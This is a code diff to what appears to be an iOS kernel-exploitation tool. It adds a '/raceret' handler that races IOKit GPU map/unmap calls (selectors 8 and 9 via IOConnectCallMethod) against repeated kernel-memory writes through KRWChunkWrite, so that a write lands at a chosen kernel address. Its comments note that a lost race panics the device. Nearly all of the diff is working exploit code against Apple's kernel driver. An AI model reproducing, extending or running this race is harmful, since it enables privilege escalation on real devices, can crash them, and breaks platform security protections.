@@ -1142,6 +1142,54 @@ static NSString *TryRespring(void)
 static uint32_t gIOConns[8];
 static int gIOConnCount = 0;
 
+// /raceret: concurrent race -- thread A loops sel8/sel9 (UAT map/unmap -> uat_retype_in/out),
+// thread B KRWChunkWrite()s at the target leaf VA. hit = write lands; miss = permission fault -> panic.
+static volatile int gRaceStop = 0;
+static volatile uint64_t gRaceMaps = 0, gRaceWrites = 0, gRaceHits = 0;
+static uint64_t gRaceAddr = 0, gRaceGva = 0;
+static uint32_t gRaceConn = 0;
+static int (*gRaceCallFn)(uint32_t, uint32_t, const uint64_t *, uint32_t, const void *, size_t,
+                          uint64_t *, uint32_t *, void *, size_t *) = NULL;
+
+static void *RaceMapThread(void *arg)
+{
+    uint32_t iters = (uint32_t)(uintptr_t)arg;
+    uint8_t sin[0x100];
+    uint8_t sout[0x1000];
+    for (uint32_t i = 0; i < iters && !gRaceStop; i++) {
+        memset(sin, 0, sizeof sin);
+        *(uint64_t *)(sin + 0x48) = 0x4000;
+        *(uint64_t *)(sin + 0x20) = gRaceGva;
+        *(uint64_t *)(sin + 0x28) = 0x4000;
+        size_t so = sizeof sout;
+        int kr = gRaceCallFn ? gRaceCallFn(gRaceConn, 8, NULL, 0, sin, sizeof sin, NULL, NULL, sout, &so) : -1;
+        if (kr == 0) {
+            uint32_t rid = *(uint32_t *)(sout + 0x24);
+            if (rid) {
+                uint64_t sc = rid;
+                gRaceCallFn(gRaceConn, 9, &sc, 1, NULL, 0, NULL, NULL, NULL, NULL);
+            }
+        }
+        __sync_fetch_and_add(&gRaceMaps, 1);
+    }
+    gRaceStop = 1;
+    return NULL;
+}
+
+static void *RaceWriteThread(void *arg)
+{
+    uint8_t z[8] = {0};
+    NSData *d = [NSData dataWithBytes:z length:8];
+    while (!gRaceStop) {
+        size_t done = 0;
+        NSString *det = nil;
+        BOOL ok = KRWChunkWrite(gRaceAddr, d, &done, &det);
+        __sync_fetch_and_add(&gRaceWrites, 1);
+        if (ok) __sync_fetch_and_add(&gRaceHits, 1);
+    }
+    return NULL;
+}
+
 // /gpublit 实验用的常驻 Metal 对象（显存 buffer + 队列）
 static id gMetalDev = nil;
 static id gMetalQueue = nil;
@@ -1544,6 +1592,30 @@ static size_t gMetalLen = 0;
             release(it);
         }
         return o;
+    }
+    if ([path isEqualToString:@"/raceret"]) {
+        uint64_t addr = strtoull((q[@"addr"] ?: @"0").UTF8String, NULL, 0);
+        uint64_t gva = strtoull((q[@"gva"] ?: @"0x1510000000").UTF8String, NULL, 0);
+        int iters = atoi((q[@"iters"] ?: @"2000").UTF8String);
+        int delayus = atoi((q[@"delayus"] ?: @"0").UTF8String);
+        int ci = q[@"ci"].length ? atoi(q[@"ci"].UTF8String) : 0;
+        if (!addr || iters <= 0) return @"usage: /raceret?addr=<leafva>&gva=0x1510000000&iters=2000[&delayus=0][&ci=0]";
+        if (ci < 0 || ci >= 8 || !gIOConns[ci]) return @"bad ci (need /ioopen first)";
+        void *iok = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_NOW);
+        gRaceCallFn = iok ? (int (*)(uint32_t, uint32_t, const uint64_t *, uint32_t, const void *, size_t,
+                                     uint64_t *, uint32_t *, void *, size_t *))dlsym(iok, "IOConnectCallMethod") : NULL;
+        if (!gRaceCallFn) return @"IOConnectCallMethod missing";
+        gRaceAddr = addr; gRaceGva = gva; gRaceConn = gIOConns[ci];
+        gRaceStop = 0; gRaceMaps = 0; gRaceWrites = 0; gRaceHits = 0;
+        pthread_t tm, tw;
+        pthread_create(&tm, NULL, RaceMapThread, (void *)(intptr_t)iters);
+        if (delayus > 0) usleep((useconds_t)delayus);
+        pthread_create(&tw, NULL, RaceWriteThread, NULL);
+        pthread_join(tm, NULL);
+        pthread_join(tw, NULL);
+        return [NSString stringWithFormat:@"raceret addr=0x%llx gva=0x%llx maps=%llu writes=%llu hits=%llu",
+                (unsigned long long)addr, (unsigned long long)gva, (unsigned long long)gRaceMaps,
+                (unsigned long long)gRaceWrites, (unsigned long long)gRaceHits];
     }
     if ([path isEqualToString:@"/iocall"]) {
         // 通用 IOConnectCallMethod（不重编就能试 selector）：klass, type, sel, scalars(hex,逗号), sin(hex), scout(n), sout(n)
